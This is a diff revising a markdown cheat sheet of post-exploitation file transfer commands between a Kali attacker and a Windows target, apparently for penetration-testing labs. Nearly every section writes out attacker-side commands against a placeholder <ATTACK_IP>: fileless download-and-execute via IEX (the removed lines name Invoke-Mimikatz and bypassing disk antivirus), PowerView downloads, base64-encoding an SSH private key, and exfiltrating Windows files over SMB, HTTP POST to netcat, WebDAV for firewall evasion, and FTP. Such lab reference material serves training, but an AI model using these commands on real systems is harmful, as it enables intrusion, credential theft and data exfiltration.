@@ -87,192 +87,205 @@ iwr http://<ATTACK_IP> -UseBasicParsing
 
 
 
-# 🔄 Windows File Transfer Commands
+# Windows File Transfer Commands
 
-1. Download (Kali to Windows)
-A. SMB (Port 445)
-How to Use: Start the SMB server on Kali inside the folder where your file is saved, then run copy on Windows cmd.exe.
+> **Quick Placeholder Guide (Change these values for your lab):**
+> - `<ATTACK_IP>`: Your Kali VPN (`tun0`) IP address.
+> - `<PORT>`: Port number (e.g., `80`, `8000`, or `21`).
+> - `<FILE_NAME>` / `<OUTPUT_FILE_NAME>`: Exact file name with extension (e.g., `upload.zip`).
+> - `<LOCAL_FOLDER_PATH>`: Folder path on your Kali machine (e.g., `/home/kali/Pictures`).
+> - `<WINDOWS_SAVE_PATH>`: Destination folder on Windows (e.g., `C:\Users\Public`).
+> - `<WINDOWS_TARGET_FILE_PATH>`: Full path of the file on Windows you want to upload.
+> - `<BASE64_STRING>`: The long encoded text string generated from a file.
 
-Kali (Start SMB Server):
+---
+
+## 1. Download (Kali to Windows)
+
+### A. SMB (Port 445)
+**How to Use:** Start an SMB server on Kali pointing to the folder where your file is saved, then copy the file from Windows `cmd.exe`.
+
+**Kali (Start Guest SMB Server):**
 ~~~bash
 sudo impacket-smbserver share -smb2support <LOCAL_FOLDER_PATH>
 ~~~
 
-Windows (cmd.exe — Copy File):
+**Windows (`cmd.exe` — Copy File):**
 ~~~cmd
 copy \\<ATTACK_IP>\share\<FILE_NAME>
 ~~~
 
-With Credentials (If Guest Access Blocked):
-How to Use: Start SMB with -user and -password on Kali, mount it as drive n: on Windows, then copy.
+**With Credentials (Use this if Windows blocks guest access):**
+**How to Use:** Start the SMB server with a username and password on Kali, mount it as drive `n:` on Windows, and copy the file.
 
-Kali (Start Authenticated SMB Server):
+**Kali (Start Authenticated SMB Server):**
 ~~~bash
 sudo impacket-smbserver share -smb2support <LOCAL_FOLDER_PATH> -user test -password test
 ~~~
 
-Windows (cmd.exe — Mount Drive & Copy):
+**Windows (`cmd.exe` — Mount Drive & Copy):**
 ~~~cmd
 net use n: \\<ATTACK_IP>\share /user:test test
 copy n:\<FILE_NAME>
 ~~~
+
 ---
 
 ### B. PowerShell Web Download (HTTP/HTTPS)
-* **How to Use:** Start a Python web server on Kali where your file is saved, then run one of the PowerShell commands on Windows.
+**How to Use:** Start a Python web server on Kali inside the folder where your file is saved, then run one of the PowerShell commands on Windows.
 
 **Kali (Start HTTP Server):**
-```bash
-python3 -m http.server 80
-```
+~~~bash
+python3 -m http.server <PORT>
+~~~
 
 **Windows (Save to Disk — `Net.WebClient`):**
-```powershell
-(New-Object Net.WebClient).DownloadFile('http://<ATTACK_IP>/PowerView.ps1', 'C:\Users\Public\PowerView.ps1')
-```
+~~~powershell
+(New-Object Net.WebClient).DownloadFile('http://<ATTACK_IP>/<FILE_NAME>', '<WINDOWS_SAVE_PATH>\<FILE_NAME>')
+~~~
 
 **Windows (Save to Disk — `Invoke-WebRequest`):**
-```powershell
-iwr http://<ATTACK_IP>/PowerView.ps1 -OutFile C:\Users\Public\PowerView.ps1
-```
+~~~powershell
+iwr http://<ATTACK_IP>/<FILE_NAME> -OutFile <WINDOWS_SAVE_PATH>\<FILE_NAME>
+~~~
 
-**Windows (Fileless in RAM — Bypasses Disk AV):**
-```powershell
-IEX (New-Object Net.WebClient).DownloadString('http://<ATTACK_IP>/Invoke-Mimikatz.ps1')
-```
+**Windows (Fileless in RAM — Runs script directly without saving to disk):**
+~~~powershell
+IEX (New-Object Net.WebClient).DownloadString('http://<ATTACK_IP>/<SCRIPT_NAME>.ps1')
+~~~
 
-**Windows (Bypass IE First-Launch Error):**
-```powershell
-iwr http://<ATTACK_IP>/PowerView.ps1 -UseBasicParsing -OutFile C:\Users\Public\PowerView.ps1
-```
+**Windows (Bypass Internet Explorer First-Launch Error):**
+~~~powershell
+iwr http://<ATTACK_IP>/<FILE_NAME> -UseBasicParsing -OutFile <WINDOWS_SAVE_PATH>\<FILE_NAME>
+~~~
 
-**Windows (Bypass Untrusted SSL Certificate):**
-```powershell
+**Windows (Bypass Untrusted SSL Certificate Error on HTTPS):**
+~~~powershell
 [System.Net.ServicePointManager]::ServerCertificateValidationCallback = {$true}
-```
+~~~
 
 ---
 
-### C. Base64 (No Network)
-* **How to Use:** Encode the file into a single-line string on Kali, paste it into Windows PowerShell to decode, then verify the MD5 hash matches.
+### C. Base64 (No Network Transfer Needed)
+**How to Use:** Convert the file into a single-line text string on Kali, copy-paste it into Windows PowerShell to turn it back into a file, and check the MD5 hash to confirm it matches.
 
-**Kali (Check MD5 Hash & Encode to Base64):**
-```bash
-md5sum id_rsa
-cat id_rsa | base64 -w 0; echo
-```
+**Kali (Check MD5 Hash & Encode File to Base64):**
+~~~bash
+md5sum <FILE_NAME>
+cat <FILE_NAME> | base64 -w 0; echo
+~~~
 
 **Windows (Decode Base64 & Verify MD5 Hash):**
-```powershell
-[IO.File]::WriteAllBytes("C:\Users\Public\id_rsa", [Convert]::FromBase64String("<BASE64_STRING>"))
-Get-FileHash C:\Users\Public\id_rsa -Algorithm md5
-```
+~~~powershell
+[IO.File]::WriteAllBytes("<WINDOWS_SAVE_PATH>\<FILE_NAME>", [Convert]::FromBase64String("<BASE64_STRING>"))
+Get-FileHash <WINDOWS_SAVE_PATH>\<FILE_NAME> -Algorithm md5
+~~~
 
 ---
 
 ### D. FTP Download (Port 21)
-* **How to Use:** Start `pyftpdlib` on Kali, then download via PowerShell or feed `ftpcommand.txt` to `ftp.exe` in a non-interactive shell.
+**How to Use:** Start `pyftpdlib` on Kali, then download the file using PowerShell or by feeding commands to `ftp.exe` in a basic shell.
 
 **Kali (Start FTP Server):**
-```bash
-sudo python3 -m pyftpdlib --port 21
-```
+~~~bash
+sudo python3 -m pyftpdlib --port <PORT>
+~~~
 
 **Windows (PowerShell Download):**
-```powershell
-(New-Object Net.WebClient).DownloadFile('ftp://<ATTACK_IP>/file.txt', 'C:\Users\Public\ftp-file.txt')
-```
+~~~powershell
+(New-Object Net.WebClient).DownloadFile('ftp://<ATTACK_IP>/<FILE_NAME>', '<WINDOWS_SAVE_PATH>\<FILE_NAME>')
+~~~
 
 **Windows (`cmd.exe` — Non-Interactive Shell):**
-```cmd
+~~~cmd
 echo open <ATTACK_IP> > ftpcommand.txt
 echo USER anonymous >> ftpcommand.txt
 echo binary >> ftpcommand.txt
-echo GET file.txt >> ftpcommand.txt
+echo GET <FILE_NAME> >> ftpcommand.txt
 echo bye >> ftpcommand.txt
 ftp -v -n -s:ftpcommand.txt
-```
+~~~
 
 ---
 
 ## 2. Upload (Windows to Kali)
 
 ### A. Base64
-* **How to Use:** Convert the target file to a Base64 string on Windows PowerShell, copy the output, and decode it back to a file on Kali.
+**How to Use:** Convert the target Windows file into a Base64 text string in PowerShell, copy the output, and decode it back into a file on Kali.
 
 **Windows (Encode File to Base64):**
-```powershell
-[Convert]::ToBase64String((Get-Content -path "C:\Windows\System32\drivers\etc\hosts" -Encoding byte))
-```
+~~~powershell
+[Convert]::ToBase64String((Get-Content -path "<WINDOWS_TARGET_FILE_PATH>" -Encoding byte))
+~~~
 
 **Kali (Decode Base64 Back to File):**
-```bash
-echo "<BASE64_STRING>" | base64 -d > hosts
-```
+~~~bash
+echo "<BASE64_STRING>" | base64 -d > <OUTPUT_FILE_NAME>
+~~~
 
 ---
 
 ### B. PowerShell Web Upload (`uploadserver` / Netcat)
-* **How to Use:** Run `uploadserver` on Kali and upload using `PSUpload.ps1`, OR listen with Netcat (`nc`) and send the Base64 file via HTTP `POST`.
+**How to Use:** Run `uploadserver` on Kali and upload files using `PSUpload.ps1`, OR listen with Netcat (`nc`) and send the Base64 file over HTTP POST.
 
 **Kali (Start Python Upload Server):**
-```bash
+~~~bash
 python3 -m uploadserver
-```
+~~~
 
 **Windows (Upload via `PSUpload.ps1`):**
-```powershell
+~~~powershell
 IEX(New-Object Net.WebClient).DownloadString('http://<ATTACK_IP>/PSUpload.ps1')
-Invoke-FileUpload -Uri http://<ATTACK_IP>:8000/upload -File C:\Windows\System32\drivers\etc\hosts
-```
+Invoke-FileUpload -Uri http://<ATTACK_IP>:<PORT>/upload -File <WINDOWS_TARGET_FILE_PATH>
+~~~
 
 **Kali (Alternative — Netcat Listener):**
-```bash
-nc -lvnp 8000
-```
+~~~bash
+nc -lvnp <PORT>
+~~~
 
-**Windows (Alternative — POST Base64 to Netcat):**
-```powershell
-$b64 = [System.convert]::ToBase64String((Get-Content -Path 'C:\Windows\System32\drivers\etc\hosts' -Encoding Byte))
-Invoke-WebRequest -Uri http://<ATTACK_IP>:8000/ -Method POST -Body $b64
-```
+**Windows (Alternative — Send Base64 via HTTP POST to Netcat):**
+~~~powershell
+$b64 = [System.convert]::ToBase64String((Get-Content -Path '<WINDOWS_TARGET_FILE_PATH>' -Encoding Byte))
+Invoke-WebRequest -Uri http://<ATTACK_IP>:<PORT>/ -Method POST -Body $b64
+~~~
 
 ---
 
 ### C. WebDAV (SMB Over HTTP — Port 80)
-* **How to Use:** Start `wsgidav` on Kali (Port 80), then copy the Windows file to `\DavWWWRoot\` to bypass SMB (Port 445) firewall blocks.
+**How to Use:** Start `wsgidav` on Kali (Port 80), then copy the Windows file to `\DavWWWRoot\` to bypass firewalls that block normal SMB (Port 445).
 
 **Kali (Start WebDAV Server):**
-```bash
-sudo wsgidav --host=0.0.0.0 --port=80 --root=/tmp --auth=anonymous
-```
+~~~bash
+sudo wsgidav --host=0.0.0.0 --port=<PORT> --root=<LOCAL_FOLDER_PATH> --auth=anonymous
+~~~
 
 **Windows (`cmd.exe` — Copy File Over WebDAV):**
-```cmd
-copy C:\Users\Public\SourceCode.zip \\<ATTACK_IP>\DavWWWRoot\
-```
+~~~cmd
+copy <WINDOWS_TARGET_FILE_PATH> \\<ATTACK_IP>\DavWWWRoot\
+~~~
 
 ---
 
 ### D. FTP Upload (Port 21)
-* **How to Use:** Start `pyftpdlib` with `--write` on Kali, then upload from Windows using PowerShell or `ftpcommand.txt`.
+**How to Use:** Start `pyftpdlib` with `--write` permission on Kali, then upload files from Windows using PowerShell or `ftpcommand.txt`.
 
 **Kali (Start Writable FTP Server):**
-```bash
-sudo python3 -m pyftpdlib --port 21 --write
-```
+~~~bash
+sudo python3 -m pyftpdlib --port <PORT> --write
+~~~
 
 **Windows (PowerShell Upload):**
-```powershell
-(New-Object Net.WebClient).UploadFile('ftp://<ATTACK_IP>/ftp-hosts', 'C:\Windows\System32\drivers\etc\hosts')
-```
+~~~powershell
+(New-Object Net.WebClient).UploadFile('ftp://<ATTACK_IP>/<OUTPUT_FILE_NAME>', '<WINDOWS_TARGET_FILE_PATH>')
+~~~
 
 **Windows (`cmd.exe` — Non-Interactive Shell):**
-```cmd
+~~~cmd
 echo open <ATTACK_IP> > ftpcommand.txt
 echo USER anonymous >> ftpcommand.txt
 echo binary >> ftpcommand.txt
-echo PUT c:\windows\system32\drivers\etc\hosts >> ftpcommand.txt
+echo PUT <WINDOWS_TARGET_FILE_PATH> >> ftpcommand.txt
 echo bye >> ftpcommand.txt
 ftp -v -n -s:ftpcommand.txt
-```
+~~~
